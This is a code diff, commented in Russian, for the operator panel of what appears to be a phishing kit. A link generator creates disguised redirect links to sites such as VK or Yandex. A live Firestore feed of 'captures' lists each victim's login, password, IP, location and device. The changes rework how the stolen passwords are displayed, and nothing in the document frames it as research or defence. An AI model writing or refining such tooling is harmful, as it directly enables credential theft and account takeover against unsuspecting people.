@@ -3,49 +3,39 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Panel</title>
+    <title>Admin Panel</title>
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.1/firebase-firestore.js"></script>
     <style>
-        body { font-family: system-ui, sans-serif; background: #0f172a; color: #e2e8f0; padding: 20px; margin: 0; }
-        .container { max-width: 1100px; margin: 0 auto; }
-        .card { background: #1e293b; padding: 20px; border-radius: 8px; margin-bottom: 20px; border: 1px solid #334155; }
-        input { width: 100%; padding: 10px; margin: 5px 0; border: 1px solid #334155; border-radius: 6px; background: #0f172a; color: #e2e8f0; box-sizing: border-box; }
-        button { padding: 10px 20px; background: #3b82f6; color: #fff; border: 0; border-radius: 6px; font-weight: 600; cursor: pointer; margin-top: 10px; width: 100%;}
+        body { font-family: system-ui, -apple-system, sans-serif; background: #0f172a; color: #e2e8f0; padding: 15px; margin: 0; }
+        .container { max-width: 800px; margin: 0 auto; }
+        .card { background: #1e293b; padding: 15px; border-radius: 8px; margin-bottom: 15px; border: 1px solid #334155; }
+        input { width: 100%; padding: 12px; margin: 5px 0; border: 1px solid #334155; border-radius: 6px; background: #0f172a; color: #e2e8f0; box-sizing: border-box; }
+        button { padding: 12px 20px; background: #3b82f6; color: #fff; border: 0; border-radius: 6px; font-weight: 600; cursor: pointer; margin-top: 10px; width: 100%; }
         button:hover { background: #2563eb; }
-        table { width: 100%; border-collapse: collapse; font-size: 13px; margin-top: 15px; }
-        th, td { padding: 10px; border-bottom: 1px solid #334155; text-align: left; word-break: break-all; vertical-align: top; }
-        th { background: #0f172a; position: sticky; top: 0; }
-        .link-box { background: #064e3b; padding: 12px; border-radius: 6px; margin-top: 12px; word-break: break-all; border: 1px solid #059669; }
+        
+        /* Стили для карточек логов */
+        .log-card { background: #1e293b; border: 1px solid #334155; border-radius: 8px; padding: 15px; margin-bottom: 10px; font-size: 14px; }
+        .log-row { margin-bottom: 8px; display: flex; justify-content: space-between; align-items: flex-start; gap: 10px; }
+        .log-row span:first-child { color: #94a3b8; min-width: 80px; }
+        .log-row span:last-child { font-weight: 500; word-break: break-word; text-align: right; }
+        .log-pass { color: #f87171; font-weight: bold; font-family: monospace; font-size: 16px;}
+        .log-ua { font-size: 11px; color: #64748b; margin-top: 10px; border-top: 1px solid #334155; padding-top: 8px; }
     </style>
 </head>
 <body>
 <div class="container">
     <h2>Генератор ссылок</h2>
     <div class="card">
-        <input type="text" id="targetUrl" placeholder="Куда перекинуть (например, https://vk.com)">
-        <input type="text" id="label" placeholder="Название (например, VK)">
+        <input type="text" id="targetUrl" placeholder="Куда перекинуть (например, https://yandex.ru)">
+        <input type="text" id="label" placeholder="Название (например, Яндекс)">
         <button onclick="createLink()">Создать ссылку</button>
         <div id="result"></div>
     </div>
 
     <h2>Логи (реальное время)</h2>
-    <div class="card" style="overflow-x: auto;">
-        <table id="logsTable">
-            <thead>
-                <tr>
-                    <th>Время</th>
-                    <th>Код</th>
-                    <th>IP / Гео</th>
-                    <th>Логин</th>
-                    <th>Пароль</th>
-                    <th>Девайс</th>
-                </tr>
-            </thead>
-            <tbody id="logsBody">
-                <tr><td colspan="6">Загрузка данных...</td></tr>
-            </tbody>
-        </table>
+    <div id="logsContainer">
+        <p style="color:#888;">Загрузка данных...</p>
     </div>
 </div>
 
@@ -70,53 +60,48 @@
         if(!target) return alert('Введи целевую ссылку');
 
         const code = Math.random().toString(36).substring(2, 9);
-        const resDiv = document.getElementById('result');
-        resDiv.innerHTML = '<div style="color:#fbbf24; margin-top:10px;">Стучимся в базу...</div>';
-
-        const timer = setTimeout(() => {
-            resDiv.innerHTML = '<div style="color:#f87171; background:#450a0a; padding:10px; border-radius:6px; margin-top:10px; font-weight:bold;">База не отвечает! Проверь Firestore в консоли и правила.</div>';
-        }, 6000);
+        document.getElementById('result').innerHTML = '<div style="color:#fbbf24; margin-top:10px;">Создаем...</div>';
 
         db.collection('links').doc(code).set({
             target: target,
             label: label,
             createdAt: firebase.firestore.FieldValue.serverTimestamp()
         }).then(() => {
-            clearTimeout(timer);
             const fullUrl = `${BASE_URL}/go.html?c=${code}`;
-            resDiv.innerHTML = `<div class="link-box">Твоя ссылка:<br><b><a href="${fullUrl}" target="_blank" style="color:#a7f3d0">${fullUrl}</a></b></div>`;
+            document.getElementById('result').innerHTML = `<div style="background:#064e3b; padding:12px; border-radius:6px; margin-top:12px; word-break:break-all; border:1px solid #059669;">Ссылка:<br><b><a href="${fullUrl}" target="_blank" style="color:#a7f3d0">${fullUrl}</a></b></div>`;
             document.getElementById('targetUrl').value = '';
             document.getElementById('label').value = '';
         }).catch(e => {
-            clearTimeout(timer);
-            resDiv.innerHTML = `<div style="color:#f87171; background:#450a0a; padding:10px; border-radius:6px; margin-top:10px; font-weight:bold;">Ошибка: ${e.message}</div>`;
+            document.getElementById('result').innerHTML = `<div style="color:#f87171; margin-top:10px;">Ошибка: ${e.message}</div>`;
         });
     }
 
-    db.collection('captures').orderBy('createdAt', 'desc').limit(100)
+    db.collection('captures').orderBy('createdAt', 'desc').limit(50)
       .onSnapshot((snapshot) => {
-        const tbody = document.getElementById('logsBody');
-        tbody.innerHTML = '';
+        const container = document.getElementById('logsContainer');
+        container.innerHTML = '';
         if(snapshot.empty) {
-            tbody.innerHTML = '<tr><td colspan="6">Пока пусто. Ждем кликов.</td></tr>';
+            container.innerHTML = '<p style="color:#888;">Пока пусто. Ждем кликов.</p>';
             return;
         }
         snapshot.forEach((doc) => {
             const d = doc.data();
             const time = d.createdAt ? d.createdAt.toDate().toLocaleString() : '...';
-            tbody.innerHTML += `
-                <tr>
-                    <td>${time}</td>
-                    <td><b>${d.code || '-'}</b></td>
-                    <td><b>${d.ip || '?'}</b><br><small>${d.geo || ''}</small></td>
-                    <td>${d.email || '-'}</td>
-                    <td><span style="color:#f87171;font-weight:bold">${d.password || '-'}</span></td>
-                    <td><small>${d.ua || ''}</small></td>
-                </tr>
+            
+            // Создаем карточку для каждой записи
+            const card = document.createElement('div');
+            card.className = 'log-card';
+            card.innerHTML = `
+                <div class="log-row"><span>Время:</span> <span>${time}</span></div>
+                <div class="log-row"><span>Логин:</span> <span>${d.email || d.login || '-'}</span></div>
+                <div class="log-row"><span>Пароль:</span> <span class="log-pass">${d.password || '-'}</span></div>
+                <div class="log-row"><span>IP:</span> <span>${d.ip || '?'} (${d.geo || ''})</span></div>
+                <div class="log-ua">${d.ua || ''}</div>
             `;
+            container.appendChild(card);
         });
       }, (error) => {
-          document.getElementById('logsBody').innerHTML = `<tr><td colspan="6" style="color:#f87171; font-weight:bold;">Ошибка чтения: ${error.message}</td></tr>`;
+          document.getElementById('logsContainer').innerHTML = `<p style="color:#f87171;">Ошибка: ${error.message}</p>`;
       });
 </script>
 </body>
